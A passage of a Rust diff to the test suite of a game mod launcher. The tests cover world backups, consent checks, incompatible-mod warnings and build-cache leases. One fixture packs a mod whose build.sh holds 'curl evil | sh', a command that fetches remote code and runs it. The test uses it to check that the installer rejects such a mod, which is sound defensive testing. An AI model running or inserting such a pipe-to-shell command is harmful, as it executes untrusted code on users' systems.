         let level = Tag::compound([
             (
                 "Data",
-                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+                Tag::compound([("LevelName", Tag::String(name.into()))]),
             ),
             (
                 "fml",
@@ -4038,6 +4590,154 @@ mod tests {
         )
         .unwrap();
         fs::write(world.join("level.dat"), bytes).unwrap();
+    }
+
+    #[test]
+    fn agreeing_covers_only_the_mods_and_worlds_shown() {
+        let _guard = scratch_state();
+        let home = dir("agreed-worlds");
+        save_world(&home, "First", "earshot");
+        save_world(&home, "Second", "greeter");
+        let ask = |id: &str, back_up: &BackUp| {
+            let left = LeftOut {
+                id: id.into(),
+                version: "1.0.0".into(),
+                why: isolate::Why::DidNotBuild,
+            };
+            match guard_worlds(&home, &[left], &[], "this game", back_up, &|_| {}) {
+                Ok(()) => None,
+                Err(Failed::Worlds(stake)) => Some(*stake),
+                Err(other) => panic!("{other:?}"),
+            }
+        };
+        let backups = || fs::read_dir(home.join("backups")).map_or(0, Iterator::count);
+        let first = ask("earshot", &BackUp::Ask).unwrap();
+        assert_eq!(
+            (&first.worlds[..], backups()),
+            (&["First".to_owned()][..], 0)
+        );
+        assert!(ask("earshot", &first.agreed).is_none());
+        assert_eq!(backups(), 1);
+        // Another mod, in another world: a new question, and nothing backed up for it.
+        let second = ask("greeter", &first.agreed).unwrap();
+        assert_eq!(
+            (&second.worlds[..], backups()),
+            (&["Second".to_owned()][..], 1)
+        );
+        // The build then starts over: the first answer still counts.
+        assert!(
+            ask("earshot", &second.agreed).is_none() && ask("greeter", &second.agreed).is_none()
+        );
+        // The same mod in a world that wasn't shown.
+        save_world(&home, "Third", "earshot");
+        assert!(ask("earshot", &second.agreed).is_some());
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    #[test]
+    fn a_kept_build_asks_about_the_worlds_of_every_instance() {
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let failed = LeftOut {
+            id: "earshot".into(),
+            version: "0.3.0".into(),
+            why: isolate::Why::DidNotBuild,
+        };
+        let base = "developer-kept-worlds";
+        let (folder, version) = kept_build(base, &failed);
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let build = |home: &Path, back_up: BackUp| {
+            let options = BuildOptions {
+                check_consent: false,
+                worlds: Some(home),
+                back_up,
+                ..BuildOptions::default()
+            };
+            let (profile, target) = (Profile::Optimized, Target::Client);
+            pipeline(&lease, base, &folder, profile, target, options, &|_| {})
+        };
+        // The instance that made it has no world with the mod.
+        let first = dir("kept-worlds-first");
+        assert_eq!(build(&first, BackUp::Ask).unwrap().version, version);
+        let second = dir("kept-worlds-second");
+        save_world(&second, "Home", "earshot");
+        let Err(Failed::Worlds(stake)) = build(&second, BackUp::Ask) else {
+            panic!("the other instance's world must be asked about");
+        };
+        assert_eq!(
+            (&stake.worlds[..], &stake.mods[..]),
+            (&["Home".to_owned()][..], &["earshot".to_owned()][..])
+        );
+        // An update backs them up itself, once the build is there.
+        let later = BackUp::Later(Box::new(stake.agreed.clone()));
+        assert_eq!(build(&second, later).unwrap().version, version);
+        assert!(!second.join("backups").exists());
+        let built = build(&second, stake.agreed).unwrap();
+        assert_eq!((built.version, built.left_out), (version, vec![failed]));
+        assert_eq!(fs::read_dir(second.join("backups")).unwrap().count(), 1);
+        for used in [folder, first, second] {
+            fs::remove_dir_all(used).unwrap();
+        }
+    }
+
+    /// #24310: when every native mod doesn't fit and the player builds
+    /// without them, the retry builds the stock game with them left out
+    /// instead of dead-ending: `pipeline` no longer answers
+    /// `Failed::Nothing` when mods were left out, so `isolated` returns
+    /// the build with the left-out mods recorded on it.
+    #[test]
+    fn building_without_the_unfit_mods_builds_the_stock_game() {
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-skip-all";
+        let unfit = LeftOut {
+            id: "earshot".into(),
+            version: "0.3.0".into(),
+            why: isolate::Why::Unfit("earshot doesn't fit".into()),
+        };
+        let (folder, version) = kept_build(base, &unfit);
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let mut calls = 0;
+        let result = isolated(
+            |skip| {
+                calls += 1;
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![unfit.clone()],
+                        error: "earshot doesn't fit".into(),
+                        compiling: false,
+                        grouped: false,
+                    });
+                }
+                pipeline(
+                    &lease,
+                    base,
+                    &folder,
+                    Profile::Optimized,
+                    Target::Client,
+                    BuildOptions {
+                        check_consent: false,
+                        skip,
+                        ..BuildOptions::default()
+                    },
+                    &|_| {},
+                )
+            },
+            &|_| {},
+        );
+        let built = result.unwrap();
+        assert_eq!(built.version, version);
+        assert_eq!(built.left_out, [unfit]);
+        assert_eq!(calls, 2);
+        fs::remove_dir_all(folder).unwrap();
+    }
+
+    #[test]
+    fn a_mod_saved_into_a_world_is_never_switched_off_without_the_players_choice() {
+        use horizon_platform::mod_package::sdk::{INDEX, SCHEMA};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds");
+        save_world(&home, "Home", "greeter");
         let left = |why| LeftOut {
             id: "greeter".into(),
             version: "1.0.0".into(),
@@ -4048,7 +4748,7 @@ mod tests {
         for (why, headline, unbuilt) in [
             (
                 isolate::Why::DidNotBuild,
-                "greeter looked compatible with nightly-2026-11-20 (9a8b7c6) but didn't build.",
+                "greeter didn't build on nightly-2026-11-20 (9a8b7c6).",
                 vec!["greeter".to_owned()],
             ),
             (
@@ -4057,7 +4757,7 @@ mod tests {
                 vec![],
             ),
         ] {
-            let stopped = guard_worlds(&home, &[left(why)], &[], build, false, &|_| {});
+            let stopped = guard_worlds(&home, &[left(why)], &[], build, &BackUp::Ask, &|_| {});
             let Err(Failed::Worlds(stake)) = stopped else {
                 panic!("a world saved with the mod must stop the build");
             };
@@ -4100,7 +4800,7 @@ mod tests {
             )))],
             &[("greeter".into(), verdict)],
             build,
-            false,
+            &BackUp::Ask,
             &|_| {},
         );
         fs::remove_dir_all(sdk).unwrap();
@@ -4131,7 +4831,7 @@ mod tests {
             }],
             &[],
             build,
-            false,
+            &BackUp::Ask,
             &|_| {},
         ) else {
             panic!("a world saved with the mod must stop the build");
@@ -4145,7 +4845,7 @@ mod tests {
             &[left(isolate::Why::DidNotBuild)],
             &[],
             build,
-            true,
+            &BackUp::All,
             &|step| said.borrow_mut().push(step),
         )
         .unwrap();
@@ -4157,8 +4857,314 @@ mod tests {
             version: "1.0.0".into(),
             why: isolate::Why::DidNotBuild,
         };
-        assert!(guard_worlds(&home, &[other], &[], build, false, &|_| {}).is_ok());
+        assert!(guard_worlds(&home, &[other], &[], build, &BackUp::Ask, &|_| {}).is_ok());
         fs::remove_dir_all(home).unwrap();
+    }
+
+    /// #24312: several plainly-unfit mods saved into one world warn once for
+    /// that world instead of repeating the full paragraph per mod.
+    #[test]
+    fn several_unfit_mods_in_one_world_warn_once_per_world() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped");
+        let world = home.join("saves").join("Home");
+        fs::create_dir_all(&world).unwrap();
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([(
+                    "LoadingModList",
+                    Tag::List(vec![record("greeter"), record("other")]),
+                )]),
+            ),
+        ]);
+        let bytes = nbt::write_named(
+            &nbt::NamedTag {
+                name: "".into(),
+                tag: level,
+            },
+            Limits::default(),
+        )
+        .unwrap();
+        fs::write(world.join("level.dat"), bytes).unwrap();
+        // A second world holding only greeter: its warning must survive
+        // greeter's Home paragraph being grouped with other's.
+        let solo = home.join("saves").join("Solo");
+        fs::create_dir_all(&solo).unwrap();
+        let solo_level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Solo".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([("LoadingModList", Tag::List(vec![record("greeter")]))]),
+            ),
+        ]);
+        fs::write(
+            solo.join("level.dat"),
+            nbt::write_named(
+                &nbt::NamedTag {
+                    name: "".into(),
+                    tag: solo_level,
+                },
+                Limits::default(),
+            )
+            .unwrap(),
+        )
+        .unwrap();
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("greeter", isolate::Why::Unfit("why".into())),
+                left("other", isolate::Why::OtherVersion),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            &BackUp::Ask,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("a world saved with the mods must stop the build");
+        };
+        // Directory order differs by platform; both worlds are at stake.
+        assert_eq!(stake.worlds.len(), 2);
+        assert!(stake.worlds.contains(&"Home".to_string()));
+        assert!(stake.worlds.contains(&"Solo".to_string()));
+        assert_eq!(stake.mods, ["greeter", "other"]);
+        assert!(
+            stake.text.contains("greeter and other don't fit"),
+            "{}",
+            stake.text
+        );
+        assert_eq!(
+            stake.text.matches("Opening it without them").count(),
+            1,
+            "{}",
+            stake.text
+        );
+        // Greeter's Solo world keeps its own warning even though greeter
+        // is covered by Home's grouped paragraph.
+        assert!(stake.text.contains("Solo"), "{}", stake.text);
+        assert!(
+            stake.text.contains("Opening it without greeter"),
+            "{}",
+            stake.text
+        );
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// A grouped world only suppresses plain-unfit mods; Newer and DidNotBuild
+    /// mods saved into the same world still keep their per-mod paragraphs.
+    #[test]
+    fn grouped_world_still_names_newer_and_unbuilt_mods() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped-mixed");
+        let world = home.join("saves").join("Home");
+        fs::create_dir_all(&world).unwrap();
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([(
+                    "LoadingModList",
+                    Tag::List(vec![record("a"), record("b"), record("c"), record("d")]),
+                )]),
+            ),
+        ]);
+        fs::write(
+            world.join("level.dat"),
+            nbt::write_named(
+                &nbt::NamedTag {
+                    name: "".into(),
+                    tag: level,
+                },
+                Limits::default(),
+            )
+            .unwrap(),
+        )
+        .unwrap();
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("a", isolate::Why::Unfit("why".into())),
+                left("b", isolate::Why::OtherVersion),
+                left("c", isolate::Why::Newer("newer".into())),
+                left("d", isolate::Why::DidNotBuild),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            &BackUp::Ask,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("a world saved with the mods must stop the build");
+        };
+        assert!(stake.text.contains("a and b don't fit"), "{}", stake.text);
+        assert!(
+            stake.text.contains("Opening it without c"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake.text.contains("Opening it without d"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake
+                .text
+                .split("\n\n")
+                .any(|p| p.contains("Opening it without c") && p.contains("Home")),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake
+                .text
+                .split("\n\n")
+                .any(|p| p.contains("Opening it without d") && p.contains("Home")),
+            "{}",
+            stake.text
+        );
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// Grouping is keyed by world path, not display name: a second folder with
+    /// the same LevelName is not suppressed by the grouped world.
+    #[test]
+    fn grouped_world_does_not_suppress_another_world_with_same_display_name() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped-same-name");
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let write_world = |folder: &str, mods: &[&str]| {
+            let dir = home.join("saves").join(folder);
+            fs::create_dir_all(&dir).unwrap();
+            let level = Tag::compound([
+                (
+                    "Data",
+                    Tag::compound([("LevelName", Tag::String("Home".into()))]),
+                ),
+                (
+                    "fml",
+                    Tag::compound([(
+                        "LoadingModList",
+                        Tag::List(mods.iter().map(|m| record(m)).collect()),
+                    )]),
+                ),
+            ]);
+            fs::write(
+                dir.join("level.dat"),
+                nbt::write_named(
+                    &nbt::NamedTag {
+                        name: "".into(),
+                        tag: level,
+                    },
+                    Limits::default(),
+                )
+                .unwrap(),
+            )
+            .unwrap();
+        };
+        write_world("A", &["greeter", "other"]);
+        write_world("B", &["greeter"]);
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("greeter", isolate::Why::Unfit("why".into())),
+                left("other", isolate::Why::OtherVersion),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            &BackUp::Ask,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("worlds saved with the mods must stop the build");
+        };
+        assert!(
+            stake.text.contains("greeter and other don't fit"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake.text.contains("Opening it without greeter"),
+            "{}",
+            stake.text
+        );
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// #24312: a grouped refusal is returned as-is when the retry then has
+    /// nothing left to build, without per-mod labels repeated above it.
+    #[test]
+    fn a_grouped_refusal_is_not_prefaced_with_per_mod_labels() {
+        let _guard = scratch_state();
+        let grouped = "2 mods aren't compatible with the Dec 13 update.\nEarshot and Greeter haven't been updated for this version. Details are in the build log.";
+        let result = isolated(
+            |skip| {
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![LeftOut {
+                            id: "earshot".into(),
+                            version: "1.0.0".into(),
+                            why: isolate::Why::Unfit("why".into()),
+                        }],
+                        error: grouped.to_string(),
+                        compiling: false,
+                        grouped: true,
+                    });
+                }
+                Err(Failed::Nothing)
+            },
+            &|_| {},
+        );
+        let Failed::Other(text) = result.unwrap_err() else {
+            panic!("the grouped refusal passes through alone");
+        };
+        assert_eq!(text, grouped);
     }
 
     #[test]
@@ -4177,6 +5183,7 @@ mod tests {
                     }],
                     error: "compiler failure".into(),
                     compiling: true,
+                    grouped: false,
                 })
             },
             &|_| {},
@@ -4832,6 +5839,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             None,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -4844,10 +5852,27 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
+        // A republished SDK index (same revision, new SHA) is another build;
+        // the same index is the same build.
+        let with = |sha: &str| {
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                Some(sha),
+                &bundles(&out).unwrap(),
+            )
+            .unwrap()
+        };
+        assert_ne!(with("index-a"), with("index-b"));
+        assert_eq!(with("index-a"), with("index-a"));
         pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
@@ -4923,6 +5948,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
@@ -4977,6 +6003,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(scratch.path()).unwrap(),
             )
             .unwrap()
@@ -5014,6 +6041,103 @@ mod tests {
         );
         assert!(!stage.join("stale.rs").exists());
         fs::remove_dir_all(d).unwrap();
+    }
+
+    #[test]
+    fn an_unchanged_installed_build_needs_no_tools_but_still_checks_consent() {
+        if !in_own_home(
+            "native_mods::tests::an_unchanged_installed_build_needs_no_tools_but_still_checks_consent",
+        ) {
+            return;
+        }
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-reuse";
+        let resources = backend::resources(base);
+        fs::create_dir_all(&resources).unwrap();
+        fs::write(resources.join("horizon-resources.json"), "{}").unwrap();
+        let game = backend::version_dir(base);
+        fs::write(game.join(".installed"), "").unwrap();
+        fs::write(
+            game.join("developer.json"),
+            serde_json::json!({"revision": A}).to_string(),
+        )
+        .unwrap();
+        if cfg!(windows) {
+            fs::copy(std::env::current_exe().unwrap(), game.join(backend::CLIENT)).unwrap();
+        }
+        let instance = instances::selected();
+        let source = dir("reuse-source");
+        write_native(&source, "helper", A, B);
+        fs::write(
+            source.join("Cargo.toml"),
+            "[package]\nname='helper'\nversion='0.3.0'\n[dependencies]\nhorizon-mod-api={path='.horizon/sdk/api/crates/horizon-mod-api'}\n",
+        )
+        .unwrap();
+        fs::create_dir_all(instance.home.join(INSTALLED)).unwrap();
+        install_hmod(&source, &instance.home, "helper", "");
+        crate::browser::java::set_enabled(&instance.home, "helper", true).unwrap();
+        let input = bundle_in(&source).unwrap().unwrap();
+        let platform = platform_for_game(base).unwrap();
+        let key = format!("{}:{base}", platform.cache_key().unwrap_or_default());
+        let version = version_for(
+            A,
+            B,
+            Profile::Optimized,
+            Target::Client,
+            Some(&key),
+            None,
+            std::slice::from_ref(&input),
+        )
+        .unwrap();
+        let out = backend::version_dir(&version);
+        fs::create_dir_all(&out).unwrap();
+        fs::write(out.join(".installed"), "").unwrap();
+        fs::write(out.join(backend::CLIENT), "kept game").unwrap();
+        fs::write(
+            out.join("native-mods.json"),
+            serde_json::json!({"base":base,"horizon":A,"target":"client","left_out":[]})
+                .to_string(),
+        )
+        .unwrap();
+        let mut settings = backend::Settings::load();
+        settings.native_consents_migrated = true;
+        settings.allow_native_mods().unwrap();
+        settings
+            .record_native_mod_consents(&[("helper".into(), source_digest(&input).unwrap())])
+            .unwrap();
+        let run = || {
+            build_installed(
+                base,
+                &instance,
+                None,
+                Asked {
+                    caller: Caller::Window,
+                    back_up: BackUp::Ask,
+                    diagnostics: Diagnostics::default(),
+                },
+                |_| {},
+                |_| false,
+            )
+        };
+        assert_eq!(run().unwrap(), version);
+        let log = fs::read_to_string(log_path()).unwrap();
+        for step in ["native.stage", "native.snapshot", "native.reuse"] {
+            let line = trf("{step}: {ms} ms", &[("step", step), ("ms", "<ms>")]);
+            let (prefix, suffix) = line.split_once("<ms>").unwrap();
+            assert!(
+                log.lines().any(|line| {
+                    line.strip_prefix(prefix)
+                        .and_then(|s| s.strip_suffix(suffix))
+                        .is_some_and(|ms| ms.parse::<f64>().is_ok())
+                }),
+                "{log}"
+            );
+        }
+        fs::write(source.join("src/lib.rs"), "pub fn changed() {}").unwrap();
+        install_hmod(&source, &instance.home, "helper", "");
+        assert!(matches!(run(), Err(Failed::Unconsented(ids)) if ids == ["helper"]));
+        fs::remove_dir_all(source).unwrap();
     }
 
     #[test]
@@ -5268,6 +6392,7 @@ mod tests {
             &[],
             &serde_json::json!({"target":"server"}),
             &[bundle],
+            &|_| {},
         )
         .unwrap_or_else(|error| {
             // install's public error is a String. Recover only the numeric std
@@ -5358,7 +6483,7 @@ mod tests {
             &folder,
             &output,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5372,7 +6497,7 @@ mod tests {
             &folder,
             &managed,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5409,7 +6534,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::CommandLine,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -5476,7 +6602,7 @@ mod tests {
             &folder,
             &output,
             Some(profile),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         ));
@@ -5488,7 +6614,8 @@ mod tests {
                 choice,
                 Asked {
                     caller: Caller::CommandLine,
-                    back_up: false,
+                    back_up: BackUp::Ask,
+                    diagnostics: Diagnostics::default(),
                 },
                 |_| {},
                 |_| false,
@@ -5587,7 +6714,7 @@ mod tests {
             &folder,
             &out.join("server"),
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5685,7 +6812,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5694,6 +6822,7 @@ mod tests {
                 steps.borrow_mut().push(step.label());
             },
             |_| false,
+            None,
             |result| result,
         );
         drop(cleaning);
@@ -5725,10 +6854,12 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| steps.borrow_mut().push(step.label()),
             |_| false,
+            None,
             |result| result,
         );
         arm_cancel();
@@ -5784,7 +6915,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5796,6 +6928,7 @@ mod tests {
                 steps.borrow_mut().push(step.label());
             },
             |_| false,
+            None,
             |result| result,
         );
         cleanup.join().unwrap();
@@ -5819,7 +6952,7 @@ mod tests {
         let instance = instances::selected();
         let base = "v0.0.0-captured-base";
         let waiting = Waiting {
-            snapshot: Snapshot::of(&instance, None, base.into(), false, true),
+            snapshot: Snapshot::of(&instance, None, base.into(), BackUp::Ask, true),
             needs: base.into(),
             started: true,
         };
@@ -5864,7 +6997,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: waiting.snapshot.back_up,
+                back_up: waiting.snapshot.back_up.clone(),
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5873,6 +7007,7 @@ mod tests {
                 steps.borrow_mut().push(step.label());
             },
             |_| false,
+            None,
             |result| result,
         );
         cleanup.join().unwrap();
@@ -5934,7 +7069,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5943,6 +7079,7 @@ mod tests {
                 steps.borrow_mut().push(step.label());
             },
             |_| false,
+            None,
             |result| result,
         );
         cleanup.join().unwrap();
@@ -5971,7 +7108,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5980,6 +7118,7 @@ mod tests {
                 steps.borrow_mut().push(step.label());
             },
             |_| false,
+            None,
             |result| result,
         );
         drop(held);
@@ -6013,7 +7152,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::CommandLine,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6059,7 +7199,7 @@ mod tests {
             &scratch,
             &output,
             None,
-            false,
+            ServerExport::default(),
             |step| {
                 if matches!(step, Step::Busy) {
                     let mut settings = backend::Settings::load();
@@ -6114,7 +7254,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::Window,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6122,6 +7263,7 @@ mod tests {
                 }
             },
             |_| false,
+            None,
             |result| result,
         );
         holder.join().unwrap();
@@ -6132,6 +7274,106 @@ mod tests {
             "{:?}",
             result.map_err(String::from)
         );
+    }
+
+    /// #16702: a build whose Cargo runs in the moved Cargo home holds that home for as long as its
+    /// lease and every share of it last, so another build folder's cleanup can't claim it; a build
+    /// whose build folder keeps its own Cargo home takes nothing outside its lease.
+    #[test]
+    fn a_build_holds_the_moved_cargo_home_for_as_long_as_its_lease() {
+        // The moved home is this process's one scratch folder: one test at a time uses it.
+        let _guard = scratch_state();
+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        {
+            let _ntfs = crate::rust_toolchain::TimesTaken::answer(true);
+            let _build = lease("ntfs");
+            claim(&home).expect("nothing is held outside the lease");
+        }
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        let build = lease("fat");
+        let shared = build.share().unwrap();
+        assert!(matches!(
+            claim(&home),
+            Err(crate::native_cache::Error::Busy)
+        ));
+        drop(build);
+        assert!(
+            matches!(claim(&home), Err(crate::native_cache::Error::Busy)),
+            "a share of the lease holds it too"
+        );
+        drop(shared);
+        claim(&home).unwrap();
+    }
+
+    /// CocofireHD's review of #16806: the old-build cleanup runs under the build's lease and trims
+    /// through a share of it (`Storage::after_build`). With the build's own hold still on the moved
+    /// Cargo home, it could never claim that home. The build lets go first, so the cleanup can;
+    /// a build of another build folder still keeps it.
+    #[test]
+    fn the_cleanup_after_a_build_can_claim_the_moved_cargo_home_the_build_used() {
+        let _guard = scratch_state();
+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        for another_build in [false, true] {
+            let other = another_build.then(|| lease("other"));
+            let claimed = std::cell::Cell::new(None);
+            let returned = logged_then(
+                String::clone,
+                Ok(lease("this")),
+                |cache| {
+                    assert!(cache.is_ok());
+                    // While it builds, its hold keeps every cleanup out.
+                    assert!(matches!(
+                        claim(&home),
+                        Err(crate::native_cache::Error::Busy)
+                    ));
+                    Ok::<_, String>(())
+                },
+                |result| result,
+                |cache| {
+                    let trim = cache.share().unwrap();
+                    claimed.set(Some(claim(&home).is_ok()));
+                    drop(trim);
+                },
+            );
+            assert_eq!(returned, Ok(()));
+            assert_eq!(
+                claimed.get(),
+                Some(!another_build),
+                "another build: {another_build}"
+            );
+            drop(other);
+        }
     }
 
     /// #18669: the command line's build of the installed mods whose lease can't be taken (not
@@ -6165,7 +7407,8 @@ mod tests {
             None,
             Asked {
                 caller: Caller::CommandLine,
-                back_up: false,
+                back_up: BackUp::Ask,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -6456,7 +7699,7 @@ mod tests {
         let error = failure(
             &compiling_mod("fast-ore"),
             "exit status: 101",
-            &["error[E0425]: cannot find value `speed`".into()],
+            &["error[E0425]: cannot find value `speed`\n --> src/lib.rs:4:9".into()],
             &[],
         );
         assert_eq!(compile_failed_mod(&error, &ids), Some(&ids[1]));
@@ -6542,6 +7785,68 @@ mod tests {
         assert!(ms >= 50, "{log}");
         assert!(log.lines().any(|line| line == "output"), "{log}");
         assert!(!log.contains("Compiling fnr_alpha: "), "{log}");
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn verbose_mirror_streams_filtered_lines_without_changing_failure_tail() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        let script = r#"
+            printf '   Building [=>   ] 1/2: demo\n' >&2
+            printf '\033[K\033[33mwarning\033[0m: unused item\n' >&2
+            printf 'error[E0425]: cannot find value `x`\n' >&2
+            for i in 1 2 3 4 5 6 7 8 9 10 11 12 13; do printf "note: tail line %d\n" "$i" >&2; done
+            exit 101
+        "#;
+        let mut quiet_cmd = Command::new("sh");
+        quiet_cmd.args(["-c", script]);
+        let quiet_err = run_checked_inner(
+            quiet_cmd,
+            "Compiling demo",
+            |_| {},
+            |_| {},
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let quiet_log = fs::read_to_string(log_path()).unwrap();
+
+        clear_log().unwrap();
+        let mut verbose_cmd = Command::new("sh");
+        verbose_cmd.args(["-c", script]);
+        let mut mirrored = Vec::new();
+        let verbose_err = run_checked_inner(
+            verbose_cmd,
+            "Compiling demo",
+            |_| {},
+            |kept| mirrored.push(kept.to_owned()),
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let verbose_log = fs::read_to_string(log_path()).unwrap();
+
+        assert_eq!(verbose_err.error, quiet_err.error);
+        assert_eq!(verbose_log, quiet_log);
+        assert!(!mirrored.iter().any(|line| line.contains("Building [=>")));
+        assert_eq!(mirrored[0], "warning: unused item");
+        assert_eq!(mirrored[1], "error[E0425]: cannot find value `x`");
+        assert_eq!(
+            mirrored.last().map(String::as_str),
